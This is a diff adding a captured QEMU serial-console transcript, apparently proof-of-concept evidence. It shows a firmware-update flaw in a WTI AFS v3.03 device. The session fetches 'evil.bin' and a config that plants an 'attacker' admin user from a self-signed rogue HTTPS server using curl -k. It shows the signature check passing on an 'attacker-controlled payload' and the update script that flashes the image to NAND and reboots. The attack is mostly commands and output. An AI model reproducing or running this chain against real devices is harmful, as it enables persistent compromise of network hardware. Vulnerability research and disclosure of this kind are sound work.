@@ -1,0 +1,223 @@
+# WTI AFS v3.03 (B12-30) - QEMU emulation transcript (real captured guest output)
+# guest kernel : armel
+# qemu command : /usr/bin/qemu-system-arm -M virt,highmem=off -cpu cortex-a15 -m 512 -nographic -kernel /home/tangzhizhuo/datasets/kernels/arm_virt/vmlinuz-6.1.0-50-armmp -initrd /tmp/b12_30_emu/boot_profile.cpio.gz -append console=ttyAMA0 rdinit=/init LD_LIBRARY_PATH=/lib:/usr/lib -netdev user,id=n0,net=192.168.0.0/24,host=192.168.0.2,hostfwd=tcp:127.0.0.1:34031-192.168.0.1:80,hostfwd=tcp:127.0.0.1:57411-192.168.0.1:443,hostfwd=tcp:127.0.0.1:48723-192.168.0.1:8080 -device virtio-net-device,netdev=n0 -drive file=/tmp/b12_30_emu/vmstate.qcow2,format=qcow2,if=none,id=hd0 -device virtio-blk-device,drive=hd0 -serial unix:/tmp/b12_30_emu/ttyS0.sock,server,nowait -qmp unix:/tmp/b12_30_emu/qmp.sock,server,nowait -monitor none -no-reboot -pidfile /tmp/b12_30_emu/qemu.pid
+# boot outcome : BootFail (web daemon not needed; readiness=no TCP listener on guest port 80)
+# prompt: commands were sent over the serial console with 'stty -echo'; output is verbatim
+
+$ stty -echo; uname -a
+Linux (none) 6.1.0-50-armmp #1 SMP Debian 6.1.176-1 (2026-07-02) armv7l GNU/Linux
+
+$ cat /etc/WTI.unit; ls -l /bin/brmd5 /bin/server /bin/curl
+TSM Version 6.59
+RSM8R4********1A
+RSM***********1A
+TSM***********1A
+-rwxr-xr-x    1 root     root         13904 Jan  1  1970 /bin/brmd5
+-rwxr-xr-x    1 root     root        141600 Jan  1  1970 /bin/curl
+-rwxr-xr-x    1 root     root       4808595 Jan  1  1970 /bin/server
+
+$ mkdir -p /tmp/ramdisk1; chmod 0777 /tmp /tmp/ramdisk1; ls -ld /tmp/ramdisk1
+drwxrwxrwx    2 root     root            40 Dec 28 10:00 /tmp/ramdisk1
+
+$ cp /etc/WTI.unit /tmp/WTI.unit; mount --bind /tmp/WTI.unit /etc/WTI.unit; echo WTI.unit-bound-rw
+WTI.unit-bound-rw
+
+$ cp /ro_verifier/evil.bin /tmp/ramdisk1/name.binary; ls -l /tmp/ramdisk1/name.binary
+-r-xr-xr-x    1 root     root        262369 Dec 28 10:00 /tmp/ramdisk1/name.binary
+
+$ tail -c 112 /tmp/ramdisk1/name.binary | od -A d -c
+0000000   U   A   R   T   I   N   T   E   L   *   *   *   *   *   *   *
+0000016   v   0   .   0   0  \0  \0  \0  \0  \0  \0  \0  \0  \0  \0  \0
+0000032   v   X   .   X   X   *   *   *   *   *   *   *   *   *   *   *
+0000048   F   L   A   S   H   W   5   R   0   *   *   *   *   *   *   *
+0000064   F   L   A   S   H   8   B   I   T   *   *   *   *   *   *   *
+0000080 006   9   p 352 251 241   s   x 342   0 373 255 205 371 033 373
+0000096   R   S   M   8   R   4   *   *   *   *   *   *   *   *   1   A
+0000112
+
+$ /bin/brmd5 /tmp/ramdisk1/name.binary; echo "brmd5(evil.bin) rc=$?"
+brmd5(evil.bin) rc=0
+
+$ ls -l /tmp/parseOK.txt /tmp/parseFAIL.txt 2>&1
+ls: /tmp/parseFAIL.txt: No such file or directory
+-rw-r--r--    1 root     root             0 Dec 28 10:00 /tmp/parseOK.txt
+
+$ ls -l /tmp/ramdisk1/name.binary; head -c 4 /tmp/ramdisk1/name.binary | od -A n -t x1
+-r-xr-xr-x    1 root     root        262337 Dec 28 10:00 /tmp/ramdisk1/name.binary
+ 27 05 19 56
+
+$ cat /tmp/unittypeextract.txt; echo; md5sum /tmp/ramdisk1/name.binary /ro_verifier/payload.uimage
+RSM8R4********1A
+063970eaa9a17378e230fbad85f91bfb  /tmp/ramdisk1/name.binary
+ba52032573a283e260e9536cb8c0ceed  /ro_verifier/payload.uimage
+
+$ dd if=/tmp/ramdisk1/name.binary bs=1 skip=64 count=47 2>/dev/null; echo
+ATTACKER-CONTROLLED PAYLOAD (not a WTI firmware
+
+$ cp /ro_verifier/bad.bin /tmp/ramdisk1/name.binary; /bin/brmd5 /tmp/ramdisk1/name.binary; echo "brmd5(bad.bin) rc=$?"
+brmd5(bad.bin) rc=1
+
+$ ls -l /tmp/parseOK.txt /tmp/parseFAIL.txt 2>&1
+ls: /tmp/parseOK.txt: No such file or directory
+-rw-r--r--    1 root     root             0 Dec 28 10:00 /tmp/parseFAIL.txt
+
+$ cp /ro_verifier/v303.bin /tmp/ramdisk1/name.binary; /bin/brmd5 /tmp/ramdisk1/name.binary; echo "brmd5(v303.bin) rc=$?"
+brmd5(v303.bin) rc=93
+
+$ ls -l /tmp/parseOK.txt /tmp/parseFAIL.txt 2>&1
+ls: /tmp/parseOK.txt: No such file or directory
+-rw-r--r--    1 root     root             0 Dec 28 10:00 /tmp/parseFAIL.txt
+
+$ /bin/curl https://192.168.0.2:8443/evil.bin --output /tmp/ramdisk1/name.binary --verbose --retry 5 --retry-delay 5 --connect-timeout 30 -s -f -k; echo "curl -k rc=$?"
+*   Trying 192.168.0.2:8443...
+* Connected to 192.168.0.2 (192.168.0.2) port 8443 (#0)
+* SSL connection using TLSv1.3 / TLS_AES_256_GCM_SHA384
+* Server certificate:
+*  subject: CN=rogue-provisioning.example
+*  start date: Dec 27 09:53:51 2026 GMT
+*  expire date: Dec 25 09:53:51 2036 GMT
+*  issuer: CN=rogue-provisioning.example
+*  SSL certificate verify result: self-signed certificate (18), continuing anyway.
+* HTTP 1.0, assume close after body
+curl -k rc=0
+
+$ ls -l /tmp/ramdisk1/name.binary; /bin/brmd5 /tmp/ramdisk1/name.binary; echo "brmd5 rc=$?"; ls /tmp/parseOK.txt /tmp/parseFAIL.txt
+-r-xr-xr-x    1 root     root        262369 Dec 28 10:00 /tmp/ramdisk1/name.binary
+brmd5 rc=0
+ls: /tmp/parseFAIL.txt: No such file or directory
+/tmp/parseOK.txt
+
+$ /bin/curl https://192.168.0.2:8443/evil.bin --output /tmp/ramdisk1/name.binary -s -f; echo "curl without -k rc=$?"
+curl without -k rc=60
+
+$ /bin/curl https://192.168.0.2:8443/config.xml --output /tmp/config.xml -s -f -k; echo "curl -k config rc=$?"
+curl -k config rc=0
+
+$ mount -t tmpfs tmpfs /flash; cp -arf /tmp/config.xml /flash/wti_config.xml; ls -l /flash/wti_config.xml
+-rw-r--r--    1 root     root           114 Dec 28 10:00 /flash/wti_config.xml
+
+$ head -c 160 /flash/wti_config.xml; echo
+<?xml version="1.0"?>
+<WTI_CONFIG attacker="rogue-dhcp-server">
+  <admin_user>attacker</admin_user>
+</WTI_CONFIG>
+
+$ mv -f /tmp/ramdisk1/name.binary /tmp/ramdisk1/image.binary1; ls -l /tmp/ramdisk1/image.binary1
+-r-xr-xr-x    1 root     root        262337 Dec 28 10:00 /tmp/ramdisk1/image.binary1
+
+$ mount -o remount,rw /etc; grep firm /etc/crontab; ls -l /etc/firm.sh
+* * * * * root /etc/firm.sh
+-rwxr-xr-x    1 root     root            13 Jan  1  1970 /etc/firm.sh
+
+$ LD_PRELOAD=/ro_verifier/wfd.so /bin/server; echo "Writefirmdotsh rc=$?"; ls -l /etc/firm.sh
+Writefirmdotsh rc=0
+-rwxr-xr-x    1 root     root          1820 Dec 28 10:00 /etc/firm.sh
+
+$ sed -n '1,40p' /etc/firm.sh
+#!/bin/bash
+
+if [ -f /tmp/ramdisk1/image.binary1 ]
+then
+# All the incremental upgrades are a tar file AND have an install.xml file
+# the firmware updates do not
+tar -jtf /tmp/ramdisk1/image.binary1 | grep -w install.xml
+if [ $? -eq 0 ]; then
+
+# do the stuff
+/bin/wtinwcon incrementalupgrade
+exit 0
+else
+# this is a big deal, lets double check to make sure its a firmware upgrade file
+# and not a messed up firmware up date file
+
+file=/etc/WTI.unit
+
+DOUBLECHECK=
+
+while IFS= read -r varname; do
+printf '%s
+' "$varname"
+
+grep -F "$varname" /tmp/unittypeextract.txt
+if [ $? -eq 0 ]; then
+DOUBLECHECK="BINGO"
+break;
+fi
+done < "$file"
+
+if [[ "$DOUBLECHECK" != BINGO ]]; then
+exit 1
+fi
+
+rm -rf /flash2/flash_erase_out*
+rm -rf /flash2/nanwrite_out*
+kill $(cat /var/run/crond.pid)
+i=1
+rm /etc/firm.sh
+
+$ sed -n '40,80p' /etc/firm.sh
+rm /etc/firm.sh
+rm /etc/crontab
+while [ $i -lt 5 ]
+do
+flash_erase /dev/mtd8 0 0 > /dev/null 2>&1
+if [ $? -eq 0 ]
+then
+nandwrite -q -b 1 -m /dev/mtd8 -p /tmp/ramdisk1/image.binary1
+if [ $? -eq 0 ]
+then
+i=5
+fi
+fi
+((i=i+1))
+done
+rm -rf /flash/upgrade
+rm -rf /flash2/updates
+touch /etc/firm_complete.txt
+sleep 5
+FILESIZE=$(stat -c%s "/tmp/ramdisk1/image.binary1")
+if [ $FILESIZE -lt $((0x03000000)) ]
+then
+fw_setenv bootcmd "nand read 90000000 00200000 03000000;setenv bootargs console=ttyO0,115200n8 root=/dev/ram0 rw;bootm 0x90000000"
+elif [ $FILESIZE -lt $((0x04000000)) ]
+then
+fw_setenv bootcmd "nand read 90000000 00200000 04000000;setenv bootargs console=ttyO0,115200n8 root=/dev/ram0 rw;bootm 0x90000000"
+elif [ $FILESIZE -lt $((0x05000000)) ]
+then
+fw_setenv bootcmd "nand read 90000000 00200000 05000000;setenv bootargs console=ttyO0,115200n8 root=/dev/ram0 rw;bootm 0x90000000"
+else
+fw_setenv bootcmd "nand read 90000000 00200000 06000000;setenv bootargs console=ttyO0,115200n8 root=/dev/ram0 rw;bootm 0x90000000"
+fi
+sleep 5
+init 6
+fi
+fi
+
+$ tail -n 22 /etc/firm.sh
+done
+rm -rf /flash/upgrade
+rm -rf /flash2/updates
+touch /etc/firm_complete.txt
+sleep 5
+FILESIZE=$(stat -c%s "/tmp/ramdisk1/image.binary1")
+if [ $FILESIZE -lt $((0x03000000)) ]
+then
+fw_setenv bootcmd "nand read 90000000 00200000 03000000;setenv bootargs console=ttyO0,115200n8 root=/dev/ram0 rw;bootm 0x90000000"
+elif [ $FILESIZE -lt $((0x04000000)) ]
+then
+fw_setenv bootcmd "nand read 90000000 00200000 04000000;setenv bootargs console=ttyO0,115200n8 root=/dev/ram0 rw;bootm 0x90000000"
+elif [ $FILESIZE -lt $((0x05000000)) ]
+then
+fw_setenv bootcmd "nand read 90000000 00200000 05000000;setenv bootargs console=ttyO0,115200n8 root=/dev/ram0 rw;bootm 0x90000000"
+else
+fw_setenv bootcmd "nand read 90000000 00200000 06000000;setenv bootargs console=ttyO0,115200n8 root=/dev/ram0 rw;bootm 0x90000000"
+fi
+sleep 5
+init 6
+fi
+fi
+
+# host-side log of the rogue HTTPS server (python3 http.server + ssl, self-signed CN=rogue-provisioning.example)
+127.0.0.1 - - [28/Dec/2026 18:00:36] "GET /evil.bin HTTP/1.1" 200 -
+127.0.0.1 - - [28/Dec/2026 18:00:37] "GET /config.xml HTTP/1.1" 200 -
+# (103 curl --verbose TLS record lines omitted above)
